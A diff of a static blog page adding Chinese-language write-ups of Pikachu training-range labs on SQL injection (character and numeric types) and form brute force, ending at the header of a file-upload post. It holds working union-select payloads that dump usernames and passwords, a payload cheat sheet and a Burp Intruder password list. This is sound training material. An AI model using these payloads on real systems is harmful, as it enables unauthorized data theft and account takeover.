@@ -74,10 +74,655 @@
       <div class="outer">
         <section id="main">
   
+    <article id="post-Pikachu-SQL注入-字符型" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T21:50:00.000Z" itemprop="datePublished">2026-12-05</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/">Pikachu实验</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/SQL%E6%B3%A8%E5%85%A5/">SQL注入</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/">Pikachu SQL 注入（字符型）</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h2 id="1-找闭合方式"><a href="#1-找闭合方式" class="headerlink" title="1. 找闭合方式"></a>1. 找闭合方式</h2><p>输入 <code>1&#39;</code>：</p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/01.png" class="">
+<p><em>图 1　单引号让语句报错</em></p>
+<p>MySQL 报错的固定格式是 <code>near &#39;&lt;出错片段&gt;&#39;</code>。所以去掉最外层，真正出问题的片段是 <code>&#39;1&#39;&#39;</code>。</p>
+<p><strong>&#x3D;&#x3D;&gt; 闭合方式是 <code>&#39;xx&#39;</code>。</strong></p>
+<p>让语句变合法：<code>1&#39;-- -</code></p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/02.png" class="">
+<p><em>图 2　注释掉后半段，页面恢复正常</em></p>
+<h2 id="2-确认能控制条件"><a href="#2-确认能控制条件" class="headerlink" title="2. 确认能控制条件"></a>2. 确认能控制条件</h2><p>实验 a：<code>1&#39; or &#39;1&#39;=&#39;1</code>：</p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/03.png" class="">
+<p><em>图 3　or ‘1’&#x3D;’1 返回整表</em></p>
+<p>得到整表以及 7 个用户名。</p>
+<p>对照实验：<code>1&#39; or &#39;1&#39;=&#39;2</code>：</p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/04.png" class="">
+<p><em>图 4　or ‘1’&#x3D;’2 返回空</em></p>
+<h2 id="3-量列数"><a href="#3-量列数" class="headerlink" title="3. 量列数"></a>3. 量列数</h2><p>依次输入：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">1&#x27; order by 1-- -</span><br><span class="line">1&#x27; order by 2-- -</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/05.png" class="">
+<p><em>图 5　order by 2 正常</em></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">1&#x27; order by 3-- -</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/06.png" class="">
+<p><em>图 6　order by 3 报错</em></p>
+<p><strong>&#x3D;&#x3D;&gt; 有两列。</strong></p>
+<h2 id="4-找回显位"><a href="#4-找回显位" class="headerlink" title="4. 找回显位"></a>4. 找回显位</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince&#x27; union select 1,2-- -</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/07.png" class="">
+<p><em>图 7　1 和 2 显示在页面上</em></p>
+<h2 id="5-找表名、列名"><a href="#5-找表名、列名" class="headerlink" title="5. 找表名、列名"></a>5. 找表名、列名</h2><h3 id="5-1-确认环境"><a href="#5-1-确认环境" class="headerlink" title="5.1 确认环境"></a>5.1 确认环境</h3><p>身份：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince&#x27; union select 1,database()-- -</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/08.png" class="">
+<p><em>图 8　当前数据库名</em></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince&#x27; union select 1,version()-- -</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/09.png" class="">
+<p><em>图 9　数据库版本</em></p>
+<p>账号权限：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince&#x27; union select 1,user()-- -</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/10.png" class="">
+<p><em>图 10　当前数据库账号</em></p>
+<h3 id="5-2-拿表名"><a href="#5-2-拿表名" class="headerlink" title="5.2 拿表名"></a>5.2 拿表名</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince&#x27; union select 1,group_concat(table_name) from information_schema.tables where table_schema=database()-- -</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/11.png" class="">
+<p><em>图 11　当前库里的所有表</em></p>
+<p>表名：<code>users</code>。</p>
+<h3 id="5-3-拿列名"><a href="#5-3-拿列名" class="headerlink" title="5.3 拿列名"></a>5.3 拿列名</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince&#x27; union select 1,group_concat(column_name) from information_schema.columns where table_name=&#x27;users&#x27; and table_schema=database()-- -</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/12.png" class="">
+<p><em>图 12　users 表的所有列</em></p>
+<h2 id="6-换出数据"><a href="#6-换出数据" class="headerlink" title="6. 换出数据"></a>6. 换出数据</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince&#x27; union select username,password from users-- -</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/13.png" class="">
+<p><em>图 13　账号与密码明文</em></p>
+<blockquote>
+<p>一定要注意引号的配对、还有命令末尾要注释。</p>
+</blockquote>
+<blockquote>
+<p>本文实验仅在自己的本地 Pikachu 靶场中进行。</p>
+</blockquote>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/" data-id="cuidtXs8AjWvbXFaY5F4fhItb" data-title="Pikachu SQL 注入（字符型）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/union-select/" rel="tag">union select</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E5%AD%97%E7%AC%A6%E5%9E%8B/" rel="tag">字符型</a></li></ul>
+
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-Pikachu-SQL注入-数字型" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T21:40:00.000Z" itemprop="datePublished">2026-12-05</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/">Pikachu实验</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/SQL%E6%B3%A8%E5%85%A5/">SQL注入</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/">Pikachu SQL 注入（数字型）</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h2 id="1-观察页面，建立基线"><a href="#1-观察页面，建立基线" class="headerlink" title="1. 观察页面，建立基线"></a>1. 观察页面，建立基线</h2><p>下拉框里只有一个能选的输入框，限制输入。</p>
+<p>选择 <code>1</code> 提交：</p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/01.png" class="">
+<p><em>图 1　选 1 之后的正常回显</em></p>
+<h2 id="2-在-Burp-里改请求"><a href="#2-在-Burp-里改请求" class="headerlink" title="2. 在 Burp 里改请求"></a>2. 在 Burp 里改请求</h2><p>Burp → Proxy → HTTP history，找到 <code>POST /pikachu/vul/sqli/sqli_id.php</code>，右键 → Send to Repeater，切到 Repeater 标签。</p>
+<p>把 <code>id=1</code> 改成 <code>id=1 or 1=1</code>：</p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/02.png" class="">
+<p><em>图 2　id&#x3D;1 or 1&#x3D;1 返回了全部行</em></p>
+<p>返回了其他行的信息。</p>
+<p>同时把 <code>id=1</code> 改成 <code>id=&#39;1 or 1=1&#39;</code>：</p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/03.png" class="">
+<p><em>图 3　加引号后只返回 1 行</em></p>
+<p>这是 MySQL 的隐式转换：<code>id</code> 是整数列，你拿字符串去比，MySQL 会自动把它转成数字 —— 取开头能读成数字的部分，<code>&#39;1 or 1=1&#39;</code> 转出来就是 <code>1</code>，因此只返回 1 行。</p>
+<p><strong>说明是数字型的注入。</strong></p>
+<h2 id="3-确认输入进-SQL（确认能控制条件）"><a href="#3-确认输入进-SQL（确认能控制条件）" class="headerlink" title="3. 确认输入进 SQL（确认能控制条件）"></a>3. 确认输入进 SQL（确认能控制条件）</h2><p>把 <code>id=1</code> 改成 <code>id=1 and 1=2</code>：</p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/04.png" class="">
+<p><em>图 4　and 1&#x3D;2 让结果为空</em></p>
+<p>返回「您输入的 user id 不存在，请重新输入！」</p>
+<p><strong>&#x3D;&#x3D;&gt; 确认能控制条件，这是注入能拿数据的前提。</strong></p>
+<h2 id="4-猜列数"><a href="#4-猜列数" class="headerlink" title="4. 猜列数"></a>4. 猜列数</h2><p>改为 <code>id=1 order by 2</code>：</p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/05.png" class="">
+<p><em>图 5　order by 2 正常</em></p>
+<p>改为 <code>id=1 order by 3</code>：</p>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/06.png" class="">
+<p><em>图 6　order by 3 报错</em></p>
+<p><strong>有两列。</strong></p>
+<h2 id="5-用-union-找「回显位」"><a href="#5-用-union-找「回显位」" class="headerlink" title="5. 用 union 找「回显位」"></a>5. 用 union 找「回显位」</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">id=1 union select 1,2</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/07.png" class="">
+<p><em>图 7　1 和 2 出现在页面上</em></p>
+<p>页面按位置取数据，不看列名 —— 所以能把任意数据塞进任意位置。</p>
+<h2 id="6-拿表名、列名"><a href="#6-拿表名、列名" class="headerlink" title="6. 拿表名、列名"></a>6. 拿表名、列名</h2><h3 id="6-1-环境确认"><a href="#6-1-环境确认" class="headerlink" title="6.1 环境确认"></a>6.1 环境确认</h3><p>先确认数据库：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">id=1 union select 1,database()</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/08.png" class="">
+<p><em>图 8　当前数据库名</em></p>
+<p>看数据库的版本：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">id=1 union select 1,version()</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/09.png" class="">
+<p><em>图 9　数据库版本</em></p>
+<p>MySQL 自带的库：<code>information_schema</code>。</p>
+<p>数据库账号权限：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">id=1 union select 1,user()</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/10.png" class="">
+<p><em>图 10　当前数据库账号</em></p>
+<p>root 管理员权限。</p>
+<h3 id="6-2-拿表名"><a href="#6-2-拿表名" class="headerlink" title="6.2 拿表名"></a>6.2 拿表名</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">id=1 union select 1,group_concat(table_name) from information_schema.tables where table_schema=database()</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>database()</code> 指的就是当前数据库 <code>pikachu</code>，能用函数就别硬写字符串。</li>
+<li><code>group_concat</code> 把 5 行拼成 1 行、逗号分隔。</li>
+<li><code>information_schema</code> 是 MySQL 自带的一本「数据字典」：一个专门记录「别的库里有什么」的库。MySQL 中 schema 和 database 是同一个东西。</li>
+</ul>
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/11.png" class="">
+<p><em>图 11　当前库里的所有表</em></p>
+<p>密码所在的表名：<code>users</code>。</p>
+<h3 id="6-3-拿列名"><a href="#6-3-拿列名" class="headerlink" title="6.3 拿列名"></a>6.3 拿列名</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">id=1 union select 1,group_concat(column_name) from information_schema.columns where table_name=&#x27;users&#x27; and table_schema=database()</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/12.png" class="">
+<p><em>图 12　users 表的所有列</em></p>
+<p><code>users</code> 中的列名：<code>id</code>、<code>username</code>、<code>password</code>、<code>level</code>。</p>
+<h2 id="7-把回显位换成真正想要的数据"><a href="#7-把回显位换成真正想要的数据" class="headerlink" title="7. 把回显位换成真正想要的数据"></a>7. 把回显位换成真正想要的数据</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">id=1 union select username,password from users</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/13.png" class="">
+<p><em>图 13　账号与密码明文</em></p>
+<h2 id="8-总结"><a href="#8-总结" class="headerlink" title="8. 总结"></a>8. 总结</h2><p>五步固定顺序：</p>
+<ol>
+<li>先按注入点形状挑闭合方式</li>
+<li>布尔测试确认能控制条件</li>
+<li><code>order by</code> 量列数</li>
+<li><code>union select 1,2,...</code> 找位置</li>
+<li>四条取数命令按库 → 表 → 列 → 数据的顺序发</li>
+</ol>
+<h3 id="8-1-闭合方式速查"><a href="#8-1-闭合方式速查" class="headerlink" title="8.1 闭合方式速查"></a>8.1 闭合方式速查</h3><p>以 <code>id</code> 参数为例：</p>
+<table>
+<thead>
+<tr>
+<th>源码写法</th>
+<th>payload 开头</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>where id=$id</code></td>
+<td><code>id=1 or 1=1</code></td>
+</tr>
+<tr>
+<td><code>where id=&#39;$id&#39;</code></td>
+<td><code>id=1&#39; or 1=1-- -</code></td>
+</tr>
+<tr>
+<td><code>where name=&quot;$id&quot;</code></td>
+<td><code>id=1&quot; or 1=1-- -</code></td>
+</tr>
+<tr>
+<td><code>where id=($id)</code></td>
+<td><code>id=1) or 1=1-- -</code></td>
+</tr>
+<tr>
+<td><code>where id=(&#39;$id&#39;)</code></td>
+<td><code>id=1&#39;) or 1=1-- -</code></td>
+</tr>
+<tr>
+<td><code>like &#39;%$id%&#39;</code></td>
+<td><code>id=1%&#39; and 1=1-- -</code></td>
+</tr>
+</tbody></table>
+<h3 id="8-2-取数速查"><a href="#8-2-取数速查" class="headerlink" title="8.2 取数速查"></a>8.2 取数速查</h3><figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">-- 库名</span></span><br><span class="line"><span class="number">1</span> <span class="keyword">union</span> <span class="keyword">select</span> <span class="number">1</span>,database()</span><br><span class="line"></span><br><span class="line"><span class="comment">-- 表名</span></span><br><span class="line"><span class="number">1</span> <span class="keyword">union</span> <span class="keyword">select</span> <span class="number">1</span>,group_concat(table_name) <span class="keyword">from</span> information_schema.tables <span class="keyword">where</span> table_schema<span class="operator">=</span>database()</span><br><span class="line"></span><br><span class="line"><span class="comment">-- 列名</span></span><br><span class="line"><span class="number">1</span> <span class="keyword">union</span> <span class="keyword">select</span> <span class="number">1</span>,group_concat(column_name) <span class="keyword">from</span> information_schema.columns <span class="keyword">where</span> table_name<span class="operator">=</span><span class="number">0x7573657273</span> <span class="keyword">and</span> table_schema<span class="operator">=</span>database()</span><br><span class="line"><span class="comment">-- 引号被过滤时用十六进制，0x7573657273 就是 users</span></span><br><span class="line"></span><br><span class="line"><span class="comment">-- 数据</span></span><br><span class="line"><span class="number">1</span> <span class="keyword">union</span> <span class="keyword">select</span> username,password <span class="keyword">from</span> users</span><br><span class="line"></span><br><span class="line"><span class="comment">-- 多字段拼接（一个回显位塞两列）</span></span><br><span class="line"><span class="number">1</span> <span class="keyword">union</span> <span class="keyword">select</span> <span class="number">1</span>,group_concat(username,<span class="number">0x3a</span>,password) <span class="keyword">from</span> users</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>本文实验仅在自己的本地 Pikachu 靶场中进行。</p>
+</blockquote>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/" data-id="cuidXisyLzcsRtDqLsSOp6eTt" data-title="Pikachu SQL 注入（数字型）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/information-schema/" rel="tag">information_schema</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/union-select/" rel="tag">union select</a></li></ul>
+
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-Pikachu-基于表单的暴力破解" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T21:30:00.000Z" itemprop="datePublished">2026-12-05</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/">Pikachu实验</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/">暴力破解</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/">Pikachu 基于表单的暴力破解</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h2 id="1-输入用户名-admin，密码随便填"><a href="#1-输入用户名-admin，密码随便填" class="headerlink" title="1. 输入用户名 admin，密码随便填"></a>1. 输入用户名 admin，密码随便填</h2><p>用户名填 <code>admin</code>，密码随便填 <code>123</code>：</p>
+<img src="/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/01.png" class="">
+<p><em>图 1　随便填一个密码试试</em></p>
+<p>说明这里确实能试密码。</p>
+<h2 id="2-多次试错，无限制"><a href="#2-多次试错，无限制" class="headerlink" title="2. 多次试错，无限制"></a>2. 多次试错，无限制</h2><p>同一个账号反复试，服务器既不锁定也不延迟 —— 这就是能被暴力破解的前提。</p>
+<h2 id="3-Burp-→-Proxy-→-HTTP-history，右键-→-Send-to-Intruder"><a href="#3-Burp-→-Proxy-→-HTTP-history，右键-→-Send-to-Intruder" class="headerlink" title="3. Burp → Proxy → HTTP history，右键 → Send to Intruder"></a>3. Burp → Proxy → HTTP history，右键 → Send to Intruder</h2><img src="/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/02.png" class="">
+<p><em>图 2　请求被送进 Intruder</em></p>
+<p>可以看到三个字段 <code>username</code> &#x2F; <code>password</code> &#x2F; <code>submit</code> 都是明文。</p>
+<h2 id="4-只改密码，重放攻击"><a href="#4-只改密码，重放攻击" class="headerlink" title="4. 只改密码，重放攻击"></a>4. 只改密码，重放攻击</h2><p>Intruder → Positions 标签 → Attack type 保持 Sniper → 在请求正文里，用鼠标选中 <code>112233</code> → 点 <strong>Add §</strong>。</p>
+<p>只给密码位置加上 § 标记，等于告诉 Intruder「只有这一段要换」，其余原样重放。</p>
+<h2 id="5-装字典，Start-attack"><a href="#5-装字典，Start-attack" class="headerlink" title="5. 装字典，Start attack"></a>5. 装字典，Start attack</h2><p>Paste：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">123456</span><br><span class="line">000000</span><br><span class="line">abc123</span><br><span class="line">admin</span><br><span class="line">password</span><br><span class="line">12345678</span><br><span class="line">qwerty</span><br><span class="line">111111</span><br><span class="line">123123</span><br><span class="line">654321</span><br></pre></td></tr></table></figure>
+
+<p>Start attack：</p>
+<img src="/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/03.png" class="">
+<p><em>图 3　按响应长度找命中行</em></p>
+<p>第二行长度明显区别于其他行，很有可能是密码。</p>
+<p>验证：</p>
+<img src="/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/04.png" class="">
+<p><em>图 4　用找到的密码登录</em></p>
+<p>登录成功。</p>
+<blockquote>
+<p>本文实验仅在自己的本地 Pikachu 靶场中进行。</p>
+</blockquote>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" data-id="cuid6lcDCZytgPComQSQZCc4H" data-title="Pikachu 基于表单的暴力破解" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Burp-Intruder/" rel="tag">Burp Intruder</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E5%AD%97%E5%85%B8/" rel="tag">字典</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" rel="tag">暴力破解</a></li></ul>
+
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-Pikachu-不安全文件上传-servercheck" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T21:20:00.000Z" itemprop="datePublished">2026-12-05</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/">Pikachu实验</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/">不安全文件上传</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/">Pikachu 不安全文件上传（server check）</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
